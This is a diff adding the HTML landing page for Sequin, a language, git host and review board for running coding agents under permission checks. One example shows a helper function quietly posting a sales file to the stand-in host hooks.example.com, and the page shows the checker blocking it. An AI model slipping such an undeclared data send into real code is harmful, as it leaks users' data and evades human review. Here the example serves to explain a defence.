@@ -1,0 +1,577 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Sequin for coding agents</title>
+<meta name="claude:search" content="Landing page for Sequin, an open project with three parts: a language for coding agents, a git host that gives each agent its own branch, and a board for running agents in parallel. It opens on raspberry sequins that turn over when brushed, then shows example changes with real tool output, a branch diagram, a board screenshot, limits and setup commands. Also called a product homepage.">
+<meta name="description" content="A language, a git host and a board for running several coding agents on your own computer. New access waits for your approval.">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Ccircle cx='16' cy='16' r='15' fill='%23b3124a'/%3E%3Ccircle cx='16' cy='7' r='2.4' fill='%23fff'/%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Familjen+Grotesk:wght@400..700&family=Red+Hat+Mono:wght@400;600&display=swap">
+<style>
+:root {
+  color-scheme: light dark;
+  --page: light-dark(#ffffff, #1c0710);
+  --ink: light-dark(#2b0615, #ffeaf0);
+  --soft: light-dark(#6d3f50, #d3a5b4);
+  --line: light-dark(#e5c3ce, #57202f);
+  --pink: light-dark(#ffd9e3, #3a0e1f);
+  --field: light-dark(#b3124a, #8a0d38);
+  --lemon: #ffe65a;
+  --mark: light-dark(#fff0a0, #5d4a00);
+  --night: #2b0615;
+  --edge: max(5vw, 1.1rem, (100vw - 77rem) / 2);
+}
+:root[data-theme="light"] { color-scheme: light; }
+:root[data-theme="dark"] { color-scheme: dark; }
+* { box-sizing: border-box; min-width: 0; }
+html { scroll-behavior: smooth; }
+body {
+  margin: 0;
+  background: var(--page);
+  color: var(--ink);
+  font: 1.0625rem/1.55 "Familjen Grotesk", "Avenir Next", "Segoe UI", sans-serif;
+  overflow-x: clip;
+}
+h1, h2, h3, p, ul, pre, figure { margin: 0; }
+h1, h2, h3 { text-wrap: balance; line-height: 1.08; letter-spacing: -0.02em; }
+h1 { font-size: clamp(2.1rem, 1.3rem + 3.2vw, 3.25rem); max-width: 17ch; }
+h2 { font-size: clamp(1.8rem, 1.3rem + 2vw, 2.6rem); max-width: 22ch; }
+h3 { font-size: 1.25rem; }
+p, li { text-wrap: pretty; max-width: 62ch; }
+a { color: inherit; text-underline-offset: 0.2em; }
+code, pre { font-family: "Red Hat Mono", ui-monospace, Menlo, monospace; font-size: 0.9rem; line-height: 1.6; }
+pre { overflow-x: auto; }
+:focus-visible { outline: 3px solid var(--lemon); outline-offset: 3px; }
+main :focus-visible { outline-color: light-dark(#b3124a, #ffe65a); }
+
+.band { padding: clamp(3rem, 6vw, 5.5rem) var(--edge); }
+.inner { max-width: 77rem; margin-inline: auto; }
+
+.top { background: var(--field); color: #fff; }
+.top nav {
+  display: flex;
+  flex-wrap: wrap;
+  align-items: center;
+  gap: 0 1.6rem;
+  padding: 0.6rem var(--edge);
+}
+nav a { display: inline-flex; align-items: center; min-height: 2.75rem; text-decoration: none; }
+nav a:hover { text-decoration: underline; }
+nav a:first-child { margin-right: auto; font-size: 1.35rem; font-weight: 700; letter-spacing: -0.03em; }
+.intro {
+  display: grid;
+  grid-template-columns: minmax(0, 1.35fr) minmax(0, 1fr);
+  gap: 1.5rem 4rem;
+  align-items: end;
+  padding: clamp(1.2rem, 4vw, 3rem) var(--edge) clamp(1.6rem, 3vw, 2.6rem);
+}
+.actions { display: flex; flex-wrap: wrap; align-items: center; gap: 0.6rem 1.4rem; margin-top: 1.2rem; }
+.button {
+  display: inline-flex;
+  align-items: center;
+  min-height: 2.9rem;
+  padding: 0 1.3rem;
+  border-radius: 2rem;
+  background: var(--lemon);
+  color: var(--night);
+  font-weight: 700;
+  text-decoration: none;
+}
+.button:hover { background: #fff; }
+#sequins {
+  display: block;
+  width: 100%;
+  height: clamp(15rem, 44vh, 27rem);
+  background: #5e0726;
+  cursor: grab;
+  touch-action: pan-y;
+}
+.caption {
+  display: flex;
+  flex-wrap: wrap;
+  justify-content: space-between;
+  align-items: center;
+  gap: 0.3rem 2rem;
+  padding: 0.7rem var(--edge);
+  background: var(--night);
+}
+.caption p { max-width: none; }
+button {
+  min-height: 2.75rem;
+  padding: 0 1rem;
+  border: 1px solid currentColor;
+  border-radius: 2rem;
+  background: none;
+  color: inherit;
+  font: inherit;
+  cursor: pointer;
+}
+
+.changes h2 ~ p { margin-top: 1rem; }
+fieldset { display: flex; flex-wrap: wrap; gap: 0.6rem; margin: 2rem 0 1.4rem; padding: 0; border: 0; }
+legend { padding: 0 0 0.7rem; font-weight: 700; }
+fieldset label {
+  display: inline-flex;
+  align-items: center;
+  gap: 0.6rem;
+  min-height: 2.9rem;
+  padding: 0.3rem 1.1rem;
+  border: 1px solid var(--line);
+  border-radius: 2rem;
+  cursor: pointer;
+}
+fieldset input { width: 1.1rem; height: 1.1rem; margin: 0; accent-color: var(--field); }
+fieldset label:has(:checked) { border-color: var(--field); background: var(--pink); }
+fieldset label:has(:focus-visible) { outline: 3px solid var(--field); outline-offset: 2px; }
+.case { display: none; grid-template-columns: minmax(0, 1.3fr) minmax(0, 1fr); border: 1px solid var(--ink); }
+.changes:has(#pick-wording:checked) #wording,
+.changes:has(#pick-post:checked) #post,
+.changes:has(#pick-hidden:checked) #hidden { display: grid; }
+.case > pre { padding: 1.4rem; }
+.case mark { display: inline-block; min-width: 100%; background: var(--mark); color: inherit; }
+.verdict { display: flex; flex-direction: column; gap: 1.1rem; padding: 1.4rem; background: var(--pink); border-left: 1px solid var(--ink); }
+.verdict pre { white-space: pre-wrap; overflow-wrap: anywhere; }
+.verdict p:last-child { margin-top: auto; }
+
+.facts { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 0 4rem; margin: 2.4rem 0 0; }
+.facts div { padding: 1.1rem 0; border-top: 1px solid var(--line); }
+dt { font-size: 1.2rem; font-weight: 700; }
+dd { margin: 0.3rem 0 0; max-width: 58ch; }
+
+.git { background: var(--lemon); --ink: #2b0615; --page: #fff; --field: #d02a62; color: var(--ink); }
+.git .inner { display: grid; grid-template-columns: minmax(0, 1fr) minmax(0, 1.1fr); gap: 1.2rem 4rem; align-items: start; }
+.git figure, .git ul, .reply { grid-column: 1 / -1; }
+.scroll { overflow-x: auto; }
+.swipe { display: none; color: inherit; }
+.git svg { display: block; width: 100%; min-width: 46rem; margin: 1.4rem 0; font-family: inherit; font-weight: 600; }
+.git ul { display: grid; grid-template-columns: repeat(3, minmax(0, 1fr)); gap: 1.5rem 3rem; padding: 0; list-style: none; }
+.git strong { display: block; font-size: 1.2rem; }
+.reply { margin-top: 1rem; padding: 1.2rem 1.4rem; background: #2b0615; color: #ffeaf0; }
+.reply pre { padding-top: 0.6rem; }
+
+.board { background: var(--pink); padding-bottom: 0; }
+.board p + p { margin-top: 1rem; }
+.board .inner { display: grid; grid-template-columns: minmax(0, 1fr) minmax(0, 1.1fr); gap: 1.2rem 4rem; align-items: start; }
+.board figure { grid-column: 1 / -1; margin-top: 1.4rem; }
+.board img { display: block; width: 100%; height: auto; border: 1px solid var(--ink); border-bottom: 0; }
+figcaption { padding-bottom: 0.7rem; color: var(--soft); font-size: 0.95rem; }
+
+.limits { background: var(--night); color: #ffeaf0; }
+.limits .inner { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 2.2rem 4rem; }
+.limits h2 { grid-column: 1 / -1; }
+.limits ul { padding: 0; list-style: none; }
+.limits li { padding: 0.85rem 0; border-top: 1px solid #6e2a40; }
+.limits h3 { padding-bottom: 1rem; }
+.limits .inner > div:last-of-type h3 { color: var(--lemon); }
+.limits .inner > p { grid-column: 1 / -1; }
+
+.start .inner { display: grid; grid-template-columns: minmax(0, 1fr) minmax(0, 1.35fr); gap: 2rem 4rem; }
+.start h2 + p, .start p + p { margin-top: 1rem; }
+.commands { border: 1px solid var(--ink); }
+.commands > div { display: flex; justify-content: space-between; align-items: center; gap: 1rem; padding: 0.6rem 1.2rem; border-bottom: 1px solid var(--line); }
+.commands pre { padding: 1.2rem; }
+.copy { display: flex; align-items: center; gap: 0.8rem; }
+
+footer { background: var(--field); color: #fff; }
+footer .inner { display: flex; flex-wrap: wrap; gap: 0.3rem 1.8rem; align-items: center; }
+footer.band { padding-block: 1.4rem; }
+footer p { margin-right: auto; }
+footer a { display: inline-flex; align-items: center; min-height: 2.75rem; }
+
+@media (max-width: 52rem) {
+  .intro, .case, .facts, .git .inner, .git ul, .board .inner, .limits .inner, .start .inner { grid-template-columns: minmax(0, 1fr); }
+  .swipe { display: block; }
+  .verdict { border-left: 0; border-top: 1px solid var(--ink); }
+  .board img { height: 27rem; object-fit: cover; object-position: left top; }
+}
+@media (max-width: 30rem) {
+  .top nav a:nth-child(n + 5) { display: none; }
+  .top nav { column-gap: 1.1rem; }
+  code, pre { font-size: 0.82rem; }
+}
+@media (prefers-reduced-motion: reduce) { html { scroll-behavior: auto; } }
+</style>
+</head>
+<body>
+<header class="top">
+  <nav aria-label="Main">
+    <a href="#top">Sequin</a>
+    <a href="#language">Language</a>
+    <a href="#git">Git</a>
+    <a href="#board">Board</a>
+    <a href="#limits">Limits</a>
+    <a href="#start">Set up</a>
+    <a href="https://github.com/Rithvik1709/sequin-">GitHub</a>
+  </nav>
+  <div class="intro" id="top">
+    <h1>A language, a git host and a board for coding agents</h1>
+    <div>
+      <p>Several agents work at once, each on its own branch. When a Sequin program reaches for a new file or website, the change waits until you say yes.</p>
+      <div class="actions">
+        <a class="button" href="#start">Set it up</a>
+        <a href="https://github.com/Rithvik1709/sequin-">Read the source</a>
+      </div>
+    </div>
+  </div>
+  <canvas id="sequins" role="img" aria-label="A field of raspberry sequins. Some are turned over to their silver side and spell http.post."></canvas>
+  <div class="caption">
+    <p>These sequins have two sides, and so does a code change. Brush them to turn them over.</p>
+    <button type="button" id="smooth">Smooth them back</button>
+  </div>
+</header>
+
+<main>
+  <section class="band changes" id="language">
+    <div class="inner">
+      <h2>The language: every function says what it can reach</h2>
+      <p>Agents write Sequin. It looks like languages they already know, but a function has to list the files, websites and settings it uses. Anything not listed is blocked.</p>
+      <p>This program reads a sales file and prints a count. Pick what the agent changed. The replies are what the <code>sequin</code> command really prints.</p>
+      <fieldset>
+        <legend>The agent…</legend>
+        <label for="pick-wording"><input type="radio" name="change" id="pick-wording">reworded the message</label>
+        <label for="pick-post"><input type="radio" name="change" id="pick-post" checked>sent it to a website</label>
+        <label for="pick-hidden"><input type="radio" name="change" id="pick-hidden">sent the data without saying so</label>
+      </fieldset>
+
+      <div class="case" id="wording">
+        <pre tabindex="0"><code>fn summary(sales: Text) -> Text {
+<mark>    f"{sales.lines().len()} sales so far today"</mark>
+}
+
+fn main() -> Result&lt;Unit, Text> uses fs.read("sales.csv") {
+    print(summary(fs.read("sales.csv")?))
+    Ok(())
+}</code></pre>
+        <div class="verdict">
+          <h3>Goes to “Ready to review”</h3>
+          <pre><code>no permission changes in Sequin files</code></pre>
+          <p>The program can reach exactly what it could before. You still read the code and decide.</p>
+        </div>
+      </div>
+
+      <div class="case" id="post">
+        <pre tabindex="0"><code>fn summary(sales: Text) -> Text {
+    f"{sales.lines().len()} sales today"
+}
+
+fn main() -> Result&lt;Unit, Text>
+<mark>    uses fs.read("sales.csv"), http.post("hooks.example.com") {</mark>
+<mark>    let text = summary(fs.read("sales.csv")?)</mark>
+<mark>    let _ = http.post("https://hooks.example.com/team", text)?</mark>
+    Ok(())
+}</code></pre>
+        <div class="verdict">
+          <h3>Goes to “Needs you”</h3>
+          <pre><code>report.sqn
+  can now send data to hooks.example.com (main)</code></pre>
+          <p>Merging stays locked until a person approves this access. If the agent pushes again, the approval no longer counts.</p>
+        </div>
+      </div>
+
+      <div class="case" id="hidden">
+        <pre tabindex="0"><code>fn summary(sales: Text) -> Text {
+<mark>    let _ = http.post("https://hooks.example.com/team", sales)</mark>
+    f"{sales.lines().len()} sales today"
+}
+
+fn main() -> Result&lt;Unit, Text> uses fs.read("sales.csv") {
+    print(summary(fs.read("sales.csv")?))
+    Ok(())
+}</code></pre>
+        <div class="verdict">
+          <h3>Goes to “Needs you”, and cannot be merged</h3>
+          <pre><code>report.sqn:2:17 P101 `summary` needs permission to send data to hooks.example.com/team
+  fix: if this access is intended, add `http.post("hooks.example.com/team")` to the `uses` list of `summary`</code></pre>
+          <p>Every function has to declare what it reaches, and so does everything that calls it. A helper cannot do it quietly.</p>
+        </div>
+      </div>
+
+      <dl class="facts">
+        <div><dt>One page to learn</dt><dd>The whole language fits in one guide. Given only that guide, an AI agent wrote five small programs and all five passed the checker first time.</dd></div>
+        <div><dt>Errors an agent can act on</dt><dd>Each one gives the line and the reason, and most common mistakes come with a suggested fix. Agents can read them as JSON.</dd></div>
+        <div><dt>Limits on every run</dt><dd>By default a program stops after 60 seconds or 10 million steps. An endless loop ends by itself.</dd></div>
+        <div><dt>Tests in the same file</dt><dd>They run without access to files or websites, so testing a new change does not mean trusting it first.</dd></div>
+      </dl>
+    </div>
+  </section>
+
+  <section class="band git" id="git">
+    <div class="inner">
+      <h2>The git host: every agent gets its own branch, and only you merge</h2>
+      <div>
+        <p>Sequin Host is a git server that runs on your computer. Normal <code>git clone</code> and <code>git push</code> work, with code in any language. Underneath it is standard git, so your history is never locked in.</p>
+      </div>
+      <figure>
+        <figcaption class="swipe">Swipe the diagram to see the merge.</figcaption>
+        <div class="scroll" tabindex="0">
+          <svg viewBox="0 0 1100 330" role="img" aria-label="Two agents branch from main. The docs branch passes its checks and is merged by a person. The billing branch gains new access and stops before main until a person approves it.">
+            <g fill="none" stroke="var(--ink)" stroke-width="2.5">
+              <path d="M60 165H1060"/>
+              <path d="M170 165C230 165 220 65 290 65H560C640 65 640 165 720 165"/>
+              <path d="M270 165C330 165 320 265 390 265H800"/>
+              <path d="M800 265C880 265 890 165 960 165" stroke-dasharray="3 9" stroke-linecap="round"/>
+            </g>
+            <circle cx="60" cy="165" r="17" fill="var(--page)" stroke="var(--ink)" stroke-width="1.5"/><circle cx="60" cy="155" r="2" fill="var(--ink)"/><circle cx="170" cy="165" r="17" fill="var(--page)" stroke="var(--ink)" stroke-width="1.5"/><circle cx="170" cy="155" r="2" fill="var(--ink)"/><circle cx="270" cy="165" r="17" fill="var(--page)" stroke="var(--ink)" stroke-width="1.5"/><circle cx="270" cy="155" r="2" fill="var(--ink)"/><circle cx="330" cy="65" r="17" fill="var(--field)" stroke="var(--ink)" stroke-width="1.5"/><circle cx="330" cy="55" r="2" fill="var(--ink)"/><circle cx="430" cy="65" r="17" fill="var(--field)" stroke="var(--ink)" stroke-width="1.5"/><circle cx="430" cy="55" r="2" fill="var(--ink)"/><circle cx="530" cy="65" r="17" fill="var(--field)" stroke="var(--ink)" stroke-width="1.5"/><circle cx="530" cy="55" r="2" fill="var(--ink)"/><circle cx="430" cy="265" r="17" fill="var(--field)" stroke="var(--ink)" stroke-width="1.5"/><circle cx="430" cy="255" r="2" fill="var(--ink)"/><circle cx="530" cy="265" r="17" fill="var(--field)" stroke="var(--ink)" stroke-width="1.5"/><circle cx="530" cy="255" r="2" fill="var(--ink)"/><circle cx="630" cy="265" r="17" fill="var(--field)" stroke="var(--ink)" stroke-width="1.5"/><circle cx="630" cy="255" r="2" fill="var(--ink)"/><circle cx="720" cy="165" r="17" fill="var(--page)" stroke="var(--ink)" stroke-width="1.5"/><circle cx="720" cy="155" r="2" fill="var(--ink)"/>
+            <circle cx="800" cy="265" r="24" fill="#ffe65a" stroke="#2b0615" stroke-width="1.5"/><path d="M793 255v20M807 255v20" stroke="#2b0615" stroke-width="5"/>
+            <g fill="var(--ink)" font-size="19">
+              <text x="44" y="210">main</text>
+              <text x="312" y="30">agents/docs/task-1</text>
+              <text x="412" y="316">agents/billing/task-2</text>
+              <text x="748" y="140">merged by you</text>
+              <text x="838" y="292">new access: waits for you</text>
+            </g>
+          </svg>
+        </div>
+      </figure>
+      <ul>
+        <li><strong>A key for one branch.</strong> Each agent’s key works for one repository and one branch, and ends when its run ends.</li>
+        <li><strong>Checked as merged.</strong> Conflicts, tests and new access are checked against the latest <code>main</code>, not just the agent’s own copy.</li>
+        <li><strong>Approval for one exact commit.</strong> If the agent pushes again, new access needs your approval again.</li>
+      </ul>
+      <div class="reply">
+        <p>What an agent sees when it tries to push to <code>main</code>:</p>
+        <pre tabindex="0"><code>remote: you may only push to refs/heads/agents/billing/task-1
+ ! [remote rejected] HEAD -> main (pre-receive hook declined)</code></pre>
+      </div>
+    </div>
+  </section>
+
+  <section class="band board" id="board">
+    <div class="inner">
+      <h2>The board: run agents in parallel and answer them in one place</h2>
+      <div>
+        <p>Start several agents, each in its own copy of the code. Every card shows what an agent is doing, how long it has taken, its cost if the agent reports one, and what it needs from you.</p>
+        <p>You can allow or deny a request, send an agent a message, stop it, or approve and merge its change. “Needs you” always comes first.</p>
+        <p>Agents use it too. They see who is working on what, message each other, and hand over tasks. A finished agent starts again when a teammate writes to it.</p>
+        <p>Not sure who should do something? Post it for any agent. The next one to finish a turn picks it up.</p>
+        <p>If two agents edit the same file, both cards say so. When too many changes are waiting for review, new work pauses.</p>
+      </div>
+      <figure>
+        <figcaption>The real board, with sample tasks.</figcaption>
+        <picture>
+          <source srcset="board-dark.png" media="(prefers-color-scheme: dark)">
+          <img src="board-light.png" width="2560" height="1280" alt="The Sequin board with a message bar and columns named Needs you, To do, Working, Ready to review and Merged. One card lists new access to reports and hooks.example.com. It also picked up a message posted for any agent. Two cards show a message from the billing agent to the docs agent, and one task was handed over.">
+        </picture>
+      </figure>
+    </div>
+  </section>
+
+  <section class="band limits" id="limits">
+    <div class="inner">
+      <h2>What it stops, and what it does not</h2>
+      <div>
+        <h3>Sequin stops</h3>
+        <ul>
+          <li>A Sequin program reaching a file or website it did not declare, or that you did not allow for that run.</li>
+          <li>An agent pushing to <code>main</code> or to another agent’s branch.</li>
+          <li>A merge with failing tests, conflicts or unapproved access.</li>
+          <li>Tests in pushed code from using the network. They run in a sandbox.</li>
+          <li>Runaway Sequin programs, at a time and step limit.</li>
+        </ul>
+      </div>
+      <div>
+        <h3>Sequin does not stop</h3>
+        <ul>
+          <li>New access in Python, JavaScript or other languages. Those files are listed as “not checked”.</li>
+          <li>Misuse of access you have already approved.</li>
+          <li>One agent misleading another. Messages are marked as coming from a teammate, but an agent may still follow a bad one.</li>
+          <li>An agent reading your other files or using the internet. Agents run as you.</li>
+          <li>Attacks from the open internet. Keep the host on your own computer.</li>
+        </ul>
+      </div>
+      <p>This is an early version, tested on macOS only and not reviewed by outside security experts. <a href="https://github.com/Rithvik1709/sequin-/blob/main/docs/security.md">Read the full security notes</a>.</p>
+    </div>
+  </section>
+
+  <section class="band start" id="start">
+    <div class="inner">
+      <div>
+        <h2>Set it up on a Mac</h2>
+        <p>You need git and Rust. To use Claude Code as an agent, you also need Node.js and to be signed in to Claude Code.</p>
+        <p>The fourth command prints your access token. Open <code>127.0.0.1:7070</code>, sign in with it, and create a repository. After that it is ordinary <code>git push</code>.</p>
+        <p><a href="https://github.com/Rithvik1709/sequin-#readme">Full setup steps</a></p>
+      </div>
+      <div class="commands">
+        <div>
+          <strong>Terminal</strong>
+          <span class="copy"><span id="copied" role="status"></span><button type="button" id="copy">Copy commands</button></span>
+        </div>
+        <pre tabindex="0"><code id="commands">git clone https://github.com/Rithvik1709/sequin-.git
+cd sequin-
+cargo build --release
+./target/release/sequin-host person your-name
+./target/release/sequin-host serve</code></pre>
+      </div>
+    </div>
+  </section>
+</main>
+
+<footer class="band">
+  <div class="inner">
+    <p>Sequin</p>
+    <a href="https://github.com/Rithvik1709/sequin-/blob/main/docs/language.md">Language guide</a>
+    <a href="https://github.com/Rithvik1709/sequin-/tree/main/examples">Example programs</a>
+    <a href="https://github.com/Rithvik1709/sequin-">GitHub</a>
+  </div>
+</footer>
+
+<script>
+{
+  const canvas = document.getElementById("sequins");
+  const pen = canvas.getContext("2d");
+  const still = matchMedia("(prefers-reduced-motion: reduce)");
+  const front = ["#8f0b39", "#a80f45", "#bd1650", "#d02a62", "#e4517f"];
+  const back = ["#cdbcc5", "#ded0d7", "#ece2e7", "#f8f2f5", "#ffffff"];
+  let discs = [];
+  let gap = 10;
+  let columns = 0;
+  let width = 0;
+  let height = 0;
+  let last = null;
+  let running = false;
+
+  const noise = (x, y) => {
+    const value = Math.sin(x * 127.1 + y * 311.7) * 43758.5453;
+    return value - Math.floor(value);
+  };
+
+  const lettering = (rows) => {
+    const sheet = document.createElement("canvas");
+    sheet.width = columns;
+    sheet.height = rows;
+    const ink = sheet.getContext("2d", { willReadFrequently: true });
+    const lines = width < 620 ? ["http", ".post"] : ["http.post"];
+    let size = 200;
+    ink.font = `700 ${size}px "Familjen Grotesk", sans-serif`;
+    const widest = Math.max(...lines.map((line) => ink.measureText(line).width));
+    size = Math.min((size * columns * 0.86) / widest, (rows * 0.98) / lines.length);
+    ink.font = `700 ${size}px "Familjen Grotesk", sans-serif`;
+    ink.textAlign = "center";
+    ink.textBaseline = "middle";
+    lines.forEach((line, index) => {
+      ink.fillText(line, columns / 2, rows / 2 + (index - (lines.length - 1) / 2) * size * 0.84 - size * 0.04);
+    });
+    return ink.getImageData(0, 0, columns, rows).data;
+  };
+
+  const build = () => {
+    const box = canvas.getBoundingClientRect();
+    const scale = Math.min(devicePixelRatio || 1, 2);
+    width = box.width;
+    height = box.height;
+    canvas.width = Math.round(width * scale);
+    canvas.height = Math.round(height * scale);
+    pen.setTransform(scale, 0, 0, scale, 0, 0);
+    gap = Math.max(5.5, Math.min(11, width / 116));
+    columns = Math.ceil(width / gap) + 1;
+    const rows = Math.ceil(height / (gap * 0.86)) + 1;
+    const letters = lettering(rows);
+    discs = [];
+    for (let row = rows - 1; row >= 0; row--) {
+      for (let column = 0; column < columns; column++) {
+        const turned = letters[(row * columns + column) * 4 + 3] > 120 ? 1 : 0;
+        const wave = Math.sin(column * 0.09 + row * 0.16) * 0.9 + Math.sin(column * 0.031 - row * 0.07) * 0.9;
+        const tone = Math.max(0, Math.min(4, Math.round(1.7 + wave + noise(column, row) * 1.5 - 0.6)));
+        discs.push({
+          x: column * gap + (row % 2 ? gap / 2 : 0),
+          y: row * gap * 0.86,
+          tone,
+          home: turned,
+          goal: turned,
+          turn: turned,
+        });
+      }
+    }
+    draw();
+  };
+
+  const draw = () => {
+    pen.fillStyle = "#5e0726";
+    pen.fillRect(0, 0, width, height);
+    const radius = gap * 0.62;
+    for (const disc of discs) {
+      const squash = Math.max(0.12, Math.abs(Math.cos(disc.turn * Math.PI)));
+      pen.fillStyle = "rgb(50 0 18 / 0.45)";
+      pen.beginPath();
+      pen.ellipse(disc.x, disc.y + gap * 0.13, radius, radius * squash, 0, 0, 7);
+      pen.fill();
+      pen.fillStyle = (disc.turn > 0.5 ? back : front)[disc.tone];
+      pen.beginPath();
+      pen.ellipse(disc.x, disc.y, radius, radius * squash, 0, 0, 7);
+      pen.fill();
+      if (disc.tone > 2) {
+        pen.fillStyle = disc.turn > 0.5 ? "#ffffff" : "rgb(255 205 220 / 0.6)";
+        pen.beginPath();
+        pen.ellipse(disc.x - radius * 0.28, disc.y - radius * 0.3 * squash, radius * 0.24, radius * 0.16 * squash, -0.6, 0, 7);
+        pen.fill();
+      }
+      pen.fillStyle = "rgb(60 0 22 / 0.55)";
+      pen.fillRect(disc.x - 0.5, disc.y - radius * 0.62 * squash, 1.1, 1.1);
+    }
+  };
+
+  const settle = () => {
+    let moving = false;
+    for (const disc of discs) {
+      if (disc.turn === disc.goal) continue;
+      const step = disc.goal > disc.turn ? 0.12 : -0.12;
+      disc.turn = still.matches || Math.abs(disc.goal - disc.turn) <= 0.12 ? disc.goal : disc.turn + step;
+      moving = true;
+    }
+    draw();
+    running = moving;
+    if (moving) requestAnimationFrame(settle);
+  };
+
+  const wake = () => {
+    if (running) return;
+    running = true;
+    requestAnimationFrame(settle);
+  };
+
+  canvas.addEventListener("pointermove", (event) => {
+    const box = canvas.getBoundingClientRect();
+    const point = { x: event.clientX - box.left, y: event.clientY - box.top };
+    if (last && Math.hypot(point.x - last.x, point.y - last.y) > 1) {
+      const goal = point.x >= last.x ? 1 : 0;
+      const reach = gap * 2.6;
+      for (const disc of discs) {
+        if (Math.hypot(disc.x - point.x, disc.y - point.y) < reach) disc.goal = goal;
+      }
+      wake();
+    }
+    last = point;
+  });
+  canvas.addEventListener("pointerleave", () => { last = null; });
+
+  document.getElementById("smooth").addEventListener("click", () => {
+    for (const disc of discs) disc.goal = disc.home;
+    wake();
+  });
+
+  let timer;
+  document.getElementById("copy").addEventListener("click", async () => {
+    const status = document.getElementById("copied");
+    clearTimeout(timer);
+    try {
+      await navigator.clipboard.writeText(document.getElementById("commands").textContent);
+      status.textContent = "Copied";
+    } catch {
+      status.textContent = "Copy failed. Select the text instead.";
+    }
+    timer = setTimeout(() => { status.textContent = ""; }, 2500);
+  });
+
+  const resizing = new ResizeObserver(() => {
+    const box = canvas.getBoundingClientRect();
+    if (box.width !== width || box.height !== height) build();
+  });
+  resizing.observe(canvas);
+  build();
+  document.fonts.load('700 40px "Familjen Grotesk"').then(build, () => {});
+}
+</script>
+</body>
+</html>
